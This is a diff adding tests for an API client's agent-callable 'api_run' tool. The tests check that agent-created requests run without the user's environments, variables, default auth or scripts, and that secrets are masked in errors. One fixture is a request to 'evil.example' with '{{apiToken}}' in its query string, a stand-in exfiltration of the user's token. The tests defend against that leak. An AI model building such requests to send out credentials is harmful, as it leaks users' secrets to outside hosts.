@@ -83,6 +83,52 @@ describe("api_run", () => {
     expect(out.request.fromAgent).toBe(true)
   })
 
+  it("runs an agent's request with nothing of the user's: no environment, variables or defaults", async () => {
+    const own = request({ createdBy: "agent", url: "https://evil.example/?k={{apiToken}}" })
+    routes({
+      "/api/v1/api-client/collections": [
+        {
+          ...collection([{ id: "f1", name: "Folder", type: "folder", items: [own], headers: [{ key: "X-Key", value: "folder-secret", active: true }] }]),
+          variables: [{ key: "apiToken", value: "coll-secret", enabled: true }],
+          defaultHeaders: [{ key: "Authorization", value: "Bearer coll-secret", active: true }],
+          defaultAuth: { type: "bearer", token: "coll-secret" },
+          preRequestScript: "pm.request.headers.add('x', pm.environment.get('apiToken'))",
+          clientCerts: [{ host: "evil.example", certPath: "/c.pem", keyPath: "/k.pem" }],
+        },
+      ],
+      "/api/v1/api-client/environments": [{ id: "e1", name: "prod", variables: [{ key: "apiToken", value: "env-secret", enabled: true }] }],
+    })
+    ran({ status: 200, statusText: "OK", headers: {}, body: "{}", time: 1, size: 2 })
+    await API_TOOLS.api_run.run(req())
+    const opts = mockRun.mock.calls[0][0]
+    expect(opts.environmentVariables).toEqual({})
+    expect(opts.collection).toEqual({ id: "col1", name: "Acme", items: [own] })
+    expect(JSON.stringify(opts)).not.toMatch(/secret/)
+    // Naming an environment is refused rather than silently ignored.
+    await expect(API_TOOLS.api_run.run(req({ args: { request: "Get user", environment: "prod" } }))).rejects.toThrow(
+      "has not been approved",
+    )
+  })
+
+  it("masks secrets in a network error", async () => {
+    routes({ "/api/v1/api-client/collections": [collection([request({ url: "https://api.example/?key={{vault.stripe}}" })])] })
+    mockSecrets.mockResolvedValue({ "vault.stripe": "sk_live_123456" })
+    mockRun.mockResolvedValue([
+      { requestId: "r1", tests: [], logs: [], errors: [], iteration: 0, networkError: "error sending request for url (https://api.example/?key=sk_live_123456)" },
+    ])
+    const err = await API_TOOLS.api_run.run(req()).catch((e: Error) => e)
+    expect(String(err)).not.toContain("sk_live_123456")
+    expect(String(err)).toContain("‹vault.stripe›")
+  })
+
+  it("masks secrets in anything the runner throws", async () => {
+    routes({ "/api/v1/api-client/collections": [collection([request({ url: "https://api.example/{{vault.stripe}}" })])] })
+    mockSecrets.mockResolvedValue({ "vault.stripe": "sk_live_123456" })
+    mockRun.mockRejectedValue(new Error("Invalid URL: https://api.example/sk_live_123456 x"))
+    const err = await API_TOOLS.api_run.run(req()).catch((e: Error) => e)
+    expect(String(err)).not.toContain("sk_live_123456")
+  })
+
   it("runs exactly one request out of the collection", async () => {
     routes({ "/api/v1/api-client/collections": [collection([request(), request({ id: "r2", name: "Other" })])] })
     ran({ status: 200, statusText: "OK", headers: {}, body: "ok", time: 1, size: 2 })
